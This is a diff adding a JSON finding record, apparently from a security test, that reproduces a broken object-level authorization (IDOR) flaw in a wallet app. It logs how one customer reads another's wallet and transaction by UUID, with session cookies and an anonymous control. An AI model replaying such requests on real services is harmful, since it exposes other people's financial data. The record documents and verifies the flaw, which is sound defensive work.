@@ -1,0 +1,89 @@
+{
+  "id": "V2",
+  "title": "Broken object-level authorization (IDOR) on wallet and transaction detail",
+  "reproduced": true,
+  "summary": "shazil reads their own wallet. rayyan, who is not the owner, reads the same wallet and a transaction that shazil sent, because the detail endpoints do not filter by owner.",
+  "checks": [
+    {
+      "check": "non-owner reads another customer's wallet by UUID",
+      "passed": true,
+      "evidence": "status 200, owner_username shazil"
+    },
+    {
+      "check": "non-party reads a transaction they were not part of",
+      "passed": true,
+      "evidence": "status 200"
+    },
+    {
+      "check": "control: anonymous request is refused",
+      "passed": true,
+      "evidence": "status 403"
+    }
+  ],
+  "exchanges": [
+    {
+      "step": "01-get-login-page-shazil",
+      "request": "GET /login/",
+      "status": 200,
+      "location": "",
+      "set_cookie": "csrftoken=1KIzK7MlYmr10kIpH88AIFYTZ9VVKtJX; expires=Fri, 03 Dec 2027 18:20:24 GMT; Max-Age=31449600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "02-login-owner-shazil",
+      "request": "POST /login/",
+      "status": 302,
+      "location": "/dashboard/",
+      "set_cookie": "sessionid=nzu3o70pnbh7e83eyuamxf8p2cwpvjqh; expires=Fri, 18 Dec 2026 18:20:25 GMT; HttpOnly; Max-Age=1209600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "03-owner-creates-transfer",
+      "request": "POST /api/transfers",
+      "status": 201,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "04-owner-reads-own-wallet",
+      "request": "GET /api/wallets/me",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "05-get-login-page-rayyan",
+      "request": "GET /login/",
+      "status": 200,
+      "location": "",
+      "set_cookie": "csrftoken=nslVXHpqWSvM7y7osOhQOruxOq87A1hc; expires=Fri, 03 Dec 2027 18:20:26 GMT; Max-Age=31449600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "06-login-other-rayyan",
+      "request": "POST /login/",
+      "status": 302,
+      "location": "/dashboard/",
+      "set_cookie": "sessionid=qzvbxklli5p49gy81k7qpksfkzhn7zeh; expires=Fri, 18 Dec 2026 18:20:27 GMT; HttpOnly; Max-Age=1209600; Path=/; SameSite=Lax"
+    },
+    {
+      "step": "07-other-customer-reads-wallet-by-uuid",
+      "request": "GET /api/wallets/4f827e3f-8412-4a05-8507-c2da74ddbfa9",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "08-non-party-reads-transaction",
+      "request": "GET /api/transactions/11380fc1-7b63-4ef6-91eb-b9b90ddf77b3",
+      "status": 200,
+      "location": "",
+      "set_cookie": ""
+    },
+    {
+      "step": "09-control-anonymous-wallet-read",
+      "request": "GET /api/wallets/4f827e3f-8412-4a05-8507-c2da74ddbfa9",
+      "status": 403,
+      "location": "",
+      "set_cookie": ""
+    }
+  ],
+  "generated_at": "2026-12-04T18:20:27+00:00"
+}
